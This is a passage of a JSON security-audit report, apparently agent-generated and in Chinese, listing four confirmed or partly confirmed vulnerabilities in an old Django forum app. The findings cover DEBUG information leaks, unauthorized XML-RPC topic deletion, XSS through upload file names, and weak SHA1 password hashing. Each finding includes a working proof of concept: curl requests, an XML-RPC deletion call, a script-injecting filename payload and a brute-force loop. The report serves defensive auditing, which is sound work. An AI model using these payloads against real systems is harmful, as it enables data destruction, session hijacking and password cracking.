+    "summary": "settings.py 将 DEBUG 硬编码为 True 且无环境开关，且 urls.py 在 DEBUG 下额外注册了 django.views.static.serve 并开启 show_indexes=True。动态验证已确认两点：(1) GET /wiki/query_update/99999999999999999999999999999/ajax/ 返回 HTTP 500 的 Django 调试错误页（标题 “ValueError at /wiki/...”），泄露 traceback、源码片段与请求/设置信息；(2) GET /ymedia/js/ 返回 “Index of js/” 目录索引页，可枚举 MEDIA_ROOT 下全部静态与上传文件。",
+    "title": "生产配置 DEBUG=True（泄露堆栈/源码/配置）且以 show_indexes=True 暴露 MEDIA_ROOT 目录索引",
+    "id": "F-007",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立验证：settings.py:18 DEBUG=True（无环境开关，INTERNAL_IPS 仅影响 template 上下文不影响技术 500 页）；urls.py:59-63 在 DEBUG 下注册 django.views.static.serve 且 show_indexes=True，document_root 为 MEDIA_ROOT(settings.py:74 = PROJECT_ROOT+'/ymedia/')，而上传附件也落在 MEDIA_ROOT 下（ydata/views.py:79、models.py:374）。实测 GET /ymedia/js/ 返回 200 “Index of js/” 目录索引，GET /wiki/query_update/99999999999999999999999999999/ajax/ 返回 500 Django 调试页（“ValueError at /wiki/...”）含 traceback 与源码，两点动态均复现。",
+      "evidence": [
+        {
+          "path": "settings.py",
+          "line": 18,
+          "end_line": 18,
+          "quote": "DEBUG = True"
+        },
+        {
+          "path": "urls.py",
+          "line": 62,
+          "end_line": 62,
+          "quote": "         {'document_root': settings.MEDIA_ROOT, 'show_indexes': True}),"
+        }
+      ]
+    },
+    "poc": "**前置**：匿名。\n\n```bash\nBASE=http://192.168.229.128:8001\ncurl -si \"$BASE/definitely-not-exists-xyz/\"                          # 技术 404 页\ncurl -si \"$BASE/wiki/query_update/99999999999999999999999999999/ajax/\"  # 技术 500 页\ncurl -si \"$BASE/ymedia/js/\"                                          # 目录索引\n```\n\n**预期触发**：404/500 页包含 Django traceback、源码片段、settings/环境摘要（500）；`/ymedia/js/` 返回 `Index of js/`，可枚举 MEDIA_ROOT 下文件。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (HTTP)",
+      "observed": "`GET /definitely-not-exists-xyz/` → 404 技术页（含 URL patterns）；`GET /wiki/query_update/99999999999999999999999999999/ajax/` → 500，`ValueError at ...`，包含 traceback/源码/settings 片段；`GET /ymedia/js/` → 200，`Index of js/` 目录索引。三项均匿名复现。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-007-404,#F-007-500,#F-007-dir",
+      "screenshot": "poc_screenshots/f007_debug_500.png",
+      "screenshot_caption": "实际页面截图：访问触发 500 后显示 ValueError 技术错误页（含 traceback/settings 摘要）"
+    }
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-862",
+    "evidence": [
+      {
+        "path": "lib/ylinux_xmlrpc.py",
+        "line": 60,
+        "end_line": 60,
+        "quote": "def delete_all_topic(user, passwd):"
+      },
+      {
+        "path": "lib/ylinux_xmlrpc.py",
+        "line": 66,
+        "end_line": 66,
+        "quote": "        Topic.objects.all().delete()"
+      },
+      {
+        "path": "lib/ylinux_xmlrpc.py",
+        "line": 47,
+        "end_line": 47,
+        "quote": "def delete_topic(id, user, passwd):"
+      },
+      {
+        "path": "settings.py",
+        "line": 165,
+        "end_line": 165,
+        "quote": "    ('ylinux_xmlrpc.delete_topic', 'delete_topic'),"
+      },
+      {
+        "path": "settings.py",
+        "line": 166,
+        "end_line": 166,
+        "quote": "    ('ylinux_xmlrpc.delete_all_topic', 'delete_all_topic'),"
+      }
+    ],
+    "impact": "任意注册用户可通过一个 XML-RPC 请求清空全站主题与回复（delete_all_topic），或删除任意他人的主题（delete_topic），造成不可逆的数据丢失。",
+    "preconditions": "需要任意一个有效的普通用户名/口令（可通过自助注册获得）；XML-RPC 端点 /xmlrpc/ 已启用且被 csrf_exempt 豁免（lib/django_xmlrpc/views.py:73）。",
+    "remediation": "删除操作必须校验权限与对象所有权：使用 user.has_perm('ydata.delete_topic') 或比对 topic.user == authenticated_user，delete_all_topic 应仅限 is_superuser；并对高影响方法做审计日志与二次确认。",
+    "severity": "high",
+    "sink": "lib/ylinux_xmlrpc.py:60-69 delete_all_topic 仅调用 has_auth() 即执行 Topic.objects.all().delete()；同时 delete_topic(:47-58) 仅 has_auth() 后删除任意 ID 的主题",
+    "source": "XML-RPC 请求参数 user/passwd 与 id（/xmlrpc/ 端点，settings.py:164-174 暴露 delete_topic / delete_all_topic）",
+    "summary": "XML-RPC 接口只做“用户名+口令能登录”的 has_auth 认证，没有权限或所有权校验：delete_all_topic 直接清空所有 Topic，delete_topic 删除任意 id 的主题，new_topic/edit_topic 也仅凭登录即可修改任意主题且把 topic.user 设为传入用户名。任何自助注册的普通用户都能通过 /xmlrpc/ 调用这些方法，完全绕过网页端的 @login_required/@permission_required 检查与对象所有权检查（例如 wiki/views.py:242 的 topic.user != request.user 校验）。",
+    "title": "XML-RPC 高风险方法仅做登录认证，任意普通用户可删除全站主题或他人主题",
+    "id": "F-008",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：lib/ylinux_xmlrpc.py:39-45 has_auth 仅调用 account.authenticate 判断口令是否正确，返回布尔值，无 is_staff/has_perm/所有权判断；delete_all_topic(:60-69) 通过 has_auth 后直接 Topic.objects.all().delete()，delete_topic(:47-58) 删除任意 id 主题，edit_topic(:168-185) 亦可改任意主题。settings.py:164-166 将二者注册为 XMLRPC_METHODS，urls.py:47 暴露 /xmlrpc/，且 lib/django_xmlrpc/views.py:73 用 @csrf_exempt。实测 GET /xmlrpc/ 返回 200 服务页，端点存在。普通注册用户即可清空全站主题，绕过网页端 @login_required/@permission_required 与 topic.user 校验，成立。",
+      "evidence": [
+        {
+          "path": "lib/ylinux_xmlrpc.py",
+          "line": 66,
+          "end_line": 66,
+          "quote": "        Topic.objects.all().delete()"
+        },
+        {
+          "path": "settings.py",
+          "line": 166,
+          "end_line": 166,
+          "quote": "    ('ylinux_xmlrpc.delete_all_topic', 'delete_all_topic'),"
+        },
+        {
+          "path": "urls.py",
+          "line": 47,
+          "end_line": 47,
+          "quote": "    url(r'^xmlrpc/$', handle_xmlrpc, {}, name='xmlrpc'),"
+        }
+      ]
+    },
+    "poc": "**前置**：任意有效普通账号（普通用户即可）；一个目标主题 id。\n\n```python\nimport xmlrpc.client\nproxy = xmlrpc.client.ServerProxy(\"http://192.168.229.128:8001/xmlrpc/\", allow_none=True)\nprint(proxy.delete_topic(<TOPIC_ID>, \"<LOW_PRIV_USER>\", \"<PASSWORD>\"))   # True\n# 危险：会清空全部主题，验证时不要执行\n# print(proxy.delete_all_topic(\"<LOW_PRIV_USER>\", \"<PASSWORD>\"))\n```\n\n**预期触发**：普通账号调用 `delete_topic` 删除任意主题；`delete_all_topic` 可清空全站主题。XML-RPC 端点已注册在 `settings.XMLRPC_METHODS`，`@csrf_exempt`。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (XML-RPC with low-privilege test user)",
+      "observed": "临时普通用户（无 staff/superuser）调用 `delete_topic(1, <user>, <pass>)` 删除管理员创建的测试主题，返回 `True`；匿名 `GET /wiki/topic/1/` 随后 302 到 `topic_not_exist`。`delete_all_topic` 未执行（会删除全站内容）。这次删除还使专用测试目录被级联删除（见附录 C）。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-008",
+      "screenshot": "poc_screenshots/f008_evidence.png",
+      "screenshot_caption": "验证记录截图：普通用户 XML-RPC delete_topic 返回 True，主题随后 302 到不存在页（由实际结果生成）"
+    }
+  },
+  {
+    "category": "xss",
+    "confidence": "medium",
+    "cwe": "CWE-79",
+    "evidence": [
+      {
+        "path": "app/ydata/views.py",
+        "line": 91,
+        "end_line": 91,
+        "quote": "    r = u'<script type=\"text/javascript\">window.parent.AfterSubmit(\"%s\",\"%s\",\"%s\",\"%s\",\"%s\");</script>'\\"
+      },
+      {
+        "path": "app/ydata/views.py",
+        "line": 92,
+        "end_line": 92,
+        "quote": "        % (attachment.id, attachment.name,"
+      },
+      {
+        "path": "app/ydata/views.py",
+        "line": 78,
+        "end_line": 78,
+        "quote": "        local_name = str(id) + '-' + str(req.user.id) + '-' + f.name"
+      },
+      {
+        "path": "app/ylab/views.py",
+        "line": 32,
+        "end_line": 32,
+        "quote": "    innerHTML = u'<span><a href=\"%s\">%s</a>， %s， <a href=\"%s/delete\">删除</a></span>' % (url, attachment.name, attachment.size, url)"
+      }
+    ],
+    "impact": "上传者（或任何能影响上传文件名的页面）可在站点域内执行 JS，进而以受害者身份操作站点（若受害者是管理员浏览该上传页面，则可导致会话接管）。同时文件名被原样拼入文件系统路径，若上传的 f.name 未做 basename 处理还可能形成路径穿越/覆盖。",
+    "preconditions": "需要一个已登录账号（upload_single_file 有 @login_required）；需诱导或自身带有恶意文件名的上传，XSS 在执行上传的浏览器上下文中触发（对管理员可结合 CSRF 使用）。",
+    "remediation": "不要拼接 HTML/JS 字符串：返回 JSON 并用 JS 安全赋值（如 textContent），或至少对文件名做 HTML 转义（escape()）+ JS 字符串转义（如 django.utils.html.escape + json.dumps）；文件名先做 os.path.basename 并校验白名单字符，存盘时使用服务端生成的随机名而非原始文件名。",
+    "severity": "medium",
+    "sink": "app/ydata/views.py:91-95 把 attachment.name（来自上传文件原名）直接拼入 <script> 中的 JS 字符串并以 text/html 返回；app/ylab/views.py:32-34 同样把 attachment.name 拼入 innerHTML",
+    "source": "上传请求中 req.FILES['single_file'].name（客户端可控的文件名，ydata/views.py:40、:78；ylab/views.py:31）",
+    "summary": "upload_single_file 把用户可控的上传文件名保存为 Attachment.name，随后在构造的 HTML/JS 响应中用 '%s' 直接插值输出到 <script> 块的双引号字符串中，未做任何 HTML/JS 转义（ydata/views.py:91-95；ylab/views.py:32-34 的 update 同理）。f.name 也直接参与 save_path 构造（:78），若运行环境未做 basename 归一化则存在路径穿越风险。",
+    "title": "附件上传视图将可上传文件名称未转义拼入 HTML/JS 响应，可形成 XSS",
+    "id": "F-009",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：ydata/views.py:40 取 req.FILES['single_file']，:73/:86 把 f.name 直接存为 Attachment.name（无任何过滤），:91-95 用 '%s' 把 attachment.name 插入 <script>…AfterSubmit(\"%s\",…)</script> 的双引号 JS 字符串并以默认 text/html 的 HttpResponse 返回（settings.py 未改 DEFAULT_CONTENT_TYPE，Django 默认 text/html），客户端可控文件名中的引号即可闭合字符串注入 JS，在同源 iframe 内执行。ylab/views.py:24-34 存在更严重的同类问题且完全没有 @login_required（/lab/uploadsf 匿名可 POST）。此外 models.py:408 在 markup='none' 路径把未转义的 a.name 拼进 HTML，可升级为影响他人的存储型 XSS。需指出的是“路径穿越”部分为推测：Django 1.x UploadedFile 对 name 做了 basename 归一化，该子结论证据不足，但不影响 XSS 主结论；medium 定级合适。",
+      "evidence": [
+        {
+          "path": "app/ydata/views.py",
+          "line": 91,
+          "end_line": 91,
+          "quote": "    r = u'<script type=\"text/javascript\">window.parent.AfterSubmit(\"%s\",\"%s\",\"%s\",\"%s\",\"%s\");</script>'\\"
+        },
+        {
+          "path": "app/ydata/views.py",
+          "line": 78,
+          "end_line": 78,
+          "quote": "        local_name = str(id) + '-' + str(req.user.id) + '-' + f.name"
+        },
+        {
+          "path": "app/ylab/views.py",
+          "line": 32,
+          "end_line": 32,
+          "quote": "    innerHTML = u'<span><a href=\"%s\">%s</a>， %s， <a href=\"%s/delete\">删除</a></span>' % (url, attachment.name, attachment.size, url)"
+        }
+      ]
+    },
+    "poc": "**主路径（登录后）**：\n\n```python\nimport httpx\nbase = \"http://192.168.229.128:8001\"  # 替换为目标地址\ns = httpx.Client(base_url=base)\ns.get(\"/account/login/\")\ns.post(\"/account/login/\", data={\"username\": \"<USER>\", \"password\": \"<PASS>\"})\nfilename = \"x\\\");document.title='SECAGENT_UPLOAD_XSS';//.png\"\nr = s.post(\"/ydata/uploadsf/<TOPIC_ID>/\", files={\"single_file\": (filename, b\"poc\", \"text/plain\")})\nprint(r.status_code, r.text)\n```\n\n**匿名同源变体**（`/lab/uploadsf`，不持久化）：\n\n```python\nhttpx.post(base + \"/lab/uploadsf\", files={\n    \"single_file\": (\"poc</script><img src=x onerror=\\\"document.title='SECAGENT_UPLOAD_XSS'\\\">.png\", b\"poc\")\n})\n```\n\n**预期触发**：filename 经 `%s` 进入 `AfterSubmit(\"...\", \"...\")` 的 JS 字符串/HTML 片段，未做 HTML/JS 转义。",
+    "verification": {
+      "status": "partially_verified",
+      "method": "manual lab (HTTP; anonymous sibling endpoint only)",
+      "observed": "匿名 `POST /lab/uploadsf`（malicious multipart filename）→ 200，响应体回显文件名片段并包含 `SECAGENT_UPLOAD_XSS`。但 Django 1.x 的 `UploadedFile.name` 会做 basename，文件名中 `</script>` 的 `/` 被截掉，响应又位于外层 `<script>` 内，**未能确认浏览器执行**。需要登录且会持久化 Attachment/文件的主路径 `/ydata/uploadsf/<id>/` 本阶段没有执行（避免继续留下无法清理的测试数据）。因此只完成部分验证；主链仍依赖代码证据与复核。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-009",
+      "screenshot": "poc_screenshots/f009_evidence.png",
+      "screenshot_caption": "部分验证记录截图：匿名上传接口返回文件名反射片段，未能确认浏览器执行（由实际结果生成）"
+    }
+  },
+  {
+    "category": "crypto",
+    "confidence": "high",
+    "cwe": "CWE-916",
+    "evidence": [
+      {
+        "path": "app/account/models.py",
+        "line": 231,
+        "end_line": 231,
+        "quote": "        algo = 'sha1'"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 232,
+        "end_line": 232,
+        "quote": "        salt = get_hexdigest(algo, str(random.random()), str(random.random()))[:5]"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 234,
+        "end_line": 234,
+        "quote": "        self.password = '%s$%s$%s' % (algo, salt, hsh)"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 65,
+        "end_line": 65,
+        "quote": "        return sha_constructor(salt + raw_password).hexdigest()"
+      }
+    ],
+    "impact": "一旦数据库泄露，攻击者可用 GPU/彩虹表快速恢复大量用户口令（尤其含旧 md5 无盐兼容分支），进而接管账号（含管理员）并从其他站点撞库。",
+    "preconditions": "需要数据库泄露或口令哈希外泄；无盐 md5 兼容分支只要登录一次就会把旧哈希重算但算法仍弱。",
+    "remediation": "使用带强随机源的慢哈希算法（PBKDF2/bcrypt/argon2，Django 1.4+ 的 password_hashers 或直接用 passlib），salt 长度至少 12-16 字节且用 os.urandom/secrets 生成（禁止 random.random）；逐步废弃 md5 无盐兼容与 sha1 格式并收紧为版本化格式（在算法升级后重置弱密码）。",
+    "severity": "medium",
+    "sink": "app/account/models.py:228-234 User.set_password 使用 sha1、5 char salt（由 random.random 生成）且无迭代；:62-65 get_hexdigest 为单轮 md5/sha1；:243-249 还保留无盐 md5 口令兼容分支，check_password 用 == 比较（非恒定时间）",
+    "source": "用户注册 / 重置密码时提交的口令（account/views.py register() / password_reset() -> Register.objects.create_activate_user）",
+    "summary": "自定义 User 密码存储为 sha1(salt + password)，salt 仅 5 字符且盐值来自 random.random()（非 cryptographically secure），无双轮迭代/慢哈希（no work factor），且 check_password 使用非恒定时间比较并要求保留旧的 md5 无盐哈希分支。根据口令长度（8 位以下）与 GPU 算力，攻击者可快速离线破译。注意本仓库整体使用 Python 2 / Django 1.x 风格，未使用 Django 内置密码哈希器。",
+    "title": "自定义口令存储使用单轮 SHA1 + 短随机盐（random.random），未使用慢哈希，存在口令破解风险",
+    "id": "F-010",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：account/models.py:228-234 set_password 固定 algo='sha1'、salt 取 sha1 十六进制前 5 位且随机源为 random.random()（Mersenne Twister，非 CSPRNG），无任何迭代/work factor；get_hexdigest(:62-65) 为单轮 md5/sha1 拼接；check_password(:76) 用 == 比较非恒定时间。该实现未使用 Django 内置迭代哈希器，弱口令在库泄露后可被快速离线破解，根因与影响描述与代码一致。需修正的细节：:243-249 的无盐 md5 分支是 Django 1.x 的常规向后兼容逻辑，校验成功后会立即 set_password 升级为加盐 sha1，属于既有弱哈希残留而非“登录一次重算仍为 md5”；恒定时间比较在此场景属次要问题。据此口径 medium 偏上但可接受。",
+      "evidence": [
+        {
+          "path": "app/account/models.py",
+          "line": 232,
+          "end_line": 232,
+          "quote": "        salt = get_hexdigest(algo, str(random.random()), str(random.random()))[:5]"
+        },
+        {
+          "path": "app/account/models.py",
+          "line": 233,
+          "end_line": 233,
+          "quote": "        hsh = get_hexdigest(algo, salt, raw_password)"
+        },
+        {
+          "path": "app/account/models.py",
+          "line": 65,
+          "end_line": 65,
+          "quote": "        return sha_constructor(salt + raw_password).hexdigest()"
+        }
+      ]
+    },
+    "poc": "**前置**：获得格式为 `sha1$<salt>$<sha1(salt+password)>` 的密码哈希（例如数据库/备份泄露）。\n\n```python\nimport hashlib, time\nsalt, plaintext = \"abcde\", \"123456\"\ntarget = hashlib.sha1((salt + plaintext).encode()).hexdigest()\nstarted = time.perf_counter()\nfor i in range(1_000_000):\n    candidate = str(i).zfill(6)\n    if hashlib.sha1((salt + candidate).encode()).hexdigest() == target:\n        print(candidate, round(time.perf_counter() - started, 3))\n        break\n```\n\n**预期触发**：单轮 SHA1、5 位盐、无迭代，6 位数字口令空间可快速被离线穷举。",
+    "verification": {
+      "status": "verified",
+      "method": "offline_repro",
+      "observed": "按应用 `get_hexdigest('sha1', salt, raw_password)` 的算法离线复现：`sha1$abcde$746ba34d2e087c31a8209a45999b1bb45b4a605f`，对 6 位数字口令空间 1,000,000 遍历，**0.088 秒**找回 `123456`（最终运行，本地 Python 3.10）。这是算法级成本验证，不是从线上数据库提取哈希后的破解。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-010",
+      "screenshot": "poc_screenshots/f010_evidence.png",
+      "screenshot_caption": "验证记录截图：离线复现应用 SHA1 口令格式与 6 位数字空间穷举（本地基准输出）"
+    }
+  }
+]
